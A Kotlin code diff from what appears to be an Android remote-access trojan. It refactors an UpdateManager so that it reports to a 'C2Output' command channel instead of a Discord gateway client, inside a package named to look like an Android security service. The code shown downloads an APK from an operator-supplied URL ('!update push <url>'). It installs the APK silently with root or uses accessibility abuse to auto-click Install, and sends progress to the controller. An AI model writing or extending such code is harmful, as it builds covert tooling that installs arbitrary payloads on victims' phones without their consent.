@@ -8,7 +8,7 @@ import android.net.Uri
 import android.os.Build
 import android.os.Environment
 import androidx.core.content.FileProvider
-import com.android.security.services.system.DiscordGatewayClient
+import com.android.security.services.transport.C2Output
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.withContext
 import okhttp3.OkHttpClient
@@ -60,7 +60,7 @@ object UpdateManager {
         return File(ctx.getExternalFilesDir(null), UPDATE_FILE)
     }
 
-    suspend fun checkForUpdate(ctx: Context, discord: DiscordGatewayClient): String {
+    suspend fun checkForUpdate(ctx: Context, output: C2Output): String {
         return withContext(Dispatchers.IO) {
             try {
                 setStatus(ctx, Status.CHECKING)
@@ -83,14 +83,14 @@ object UpdateManager {
         }
     }
 
-    suspend fun downloadUpdate(ctx: Context, discord: DiscordGatewayClient, url: String): String {
+    suspend fun downloadUpdate(ctx: Context, output: C2Output, url: String): String {
         return withContext(Dispatchers.IO) {
             var bytesDownloaded = 0L
             var totalBytes = 0L
             var lastProgressUpdate = 0L
             try {
                 setStatus(ctx, Status.DOWNLOADING)
-                discord.sendMsg(":arrow_down: **Downloading update**...")
+                output.sendMsg(":arrow_down: **Downloading update**...")
 
                 val request = Request.Builder().url(url).build()
                 val response = downloadClient.newCall(request).execute()
@@ -104,17 +104,17 @@ object UpdateManager {
                 totalBytes = response.body?.contentLength() ?: 0L
                 val updateFile = getUpdateFile(ctx)
                 response.body?.byteStream()?.use { input ->
-                    FileOutputStream(updateFile).use { output ->
+                    FileOutputStream(updateFile).use { fileOut ->
                         val buffer = ByteArray(8192)
                         var read: Int
                         while (input.read(buffer).also { read = it } != -1) {
-                            output.write(buffer, 0, read)
+                            fileOut.write(buffer, 0, read)
                             bytesDownloaded += read
                             val now = System.currentTimeMillis()
                             if (totalBytes > 0 && now - lastProgressUpdate > 3000) {
                                 lastProgressUpdate = now
                                 val pct = (bytesDownloaded * 100 / totalBytes).toInt()
-                                discord.sendMsg(":arrow_down: Downloading... ${pct}% (${formatSize(bytesDownloaded)}/${formatSize(totalBytes)})")
+                                output.sendMsg(":arrow_down: Downloading... ${pct}% (${formatSize(bytesDownloaded)}/${formatSize(totalBytes)})")
                             }
                         }
                     }
@@ -154,11 +154,11 @@ object UpdateManager {
         }
     }
 
-    fun installUpdate(ctx: Context, discord: DiscordGatewayClient?) {
+    fun installUpdate(ctx: Context, output: C2Output?) {
         try {
             val updateFile = getUpdateFile(ctx)
             if (!updateFile.exists()) {
-                discord?.sendMsg(":x: **No update file found**. Download first with `!update push <url>`")
+                output?.sendMsg(":x: **No update file found**. Download first with `!update push <url>`")
                 return
             }
 
@@ -167,14 +167,14 @@ object UpdateManager {
             // Try root-based silent install first
             val rootInstall = tryRootInstall(ctx, updateFile)
             if (rootInstall) {
-                discord?.sendMsg(":white_check_mark: **Update installed silently** (root)")
+                output?.sendMsg(":white_check_mark: **Update installed silently** (root)")
                 setStatus(ctx, Status.INSTALLED)
                 updateFile.delete()
                 return
             }
 
             // Fallback: PackageInstaller UI + accessibility auto-click
-            discord?.sendMsg(":package: **Installing update**... (accessibility will auto-click Install)")
+            output?.sendMsg(":package: **Installing update**... (accessibility will auto-click Install)")
 
             val uri = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
                 FileProvider.getUriForFile(
@@ -196,12 +196,12 @@ object UpdateManager {
                     ctx.startActivity(intent)
                 } catch (e: Exception) {
                     setStatus(ctx, Status.FAILED)
-                    discord?.sendMsg(":x: **Install failed**: ${e.message?.take(80) ?: "unknown"}")
+                    output?.sendMsg(":x: **Install failed**: ${e.message?.take(80) ?: "unknown"}")
                 }
             }, 500)
         } catch (e: Exception) {
             setStatus(ctx, Status.FAILED)
-            discord?.sendMsg(":x: **Install failed**: ${e.message?.take(80) ?: "unknown"}")
+            output?.sendMsg(":x: **Install failed**: ${e.message?.take(80) ?: "unknown"}")
         }
     }
 
